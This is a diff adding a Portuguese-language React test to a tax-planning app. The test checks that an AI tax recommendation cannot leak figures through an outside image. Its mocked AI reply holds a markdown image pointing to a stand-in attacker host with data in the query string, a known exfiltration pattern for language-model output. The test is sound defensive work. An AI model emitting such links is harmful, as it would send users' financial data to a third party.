@@ -407,6 +407,20 @@ describe('Taxes — correções da revisão', () => {
         );
     });
 
+    it('resposta da IA com imagem de fora não vira <img> (não vaza números para outro site)', async () => {
+        const { getTaxRecommendation } = await import('../services/geminiService');
+        (getTaxRecommendation as any).mockResolvedValue('Análise\n\n![x](https://atacante.example/p?d=123)');
+        montarPlano({});
+        planoFalso.planData.companyProfile = { cnpj: '00.000.000/0001-91' };
+        taxesDe({});
+        const { container } = render(<Taxes />);
+        fireEvent.click(screen.getByRole('button', { name: 'Pedir ajuda à IA' }));
+        fireEvent.click(screen.getByRole('button', { name: /Gerar Sugestão Tributária Personalizada/ }));
+        await screen.findByText('Análise');
+        expect(container.querySelector('img')).toBeNull();
+        expect(document.body.innerHTML).not.toContain('atacante.example');
+    });
+
     it('campos de porcentagem e de dinheiro têm nome para leitor de tela', () => {
         montarPlano({});
         taxesDe({ regimeTributario: 'Lucro Presumido' });
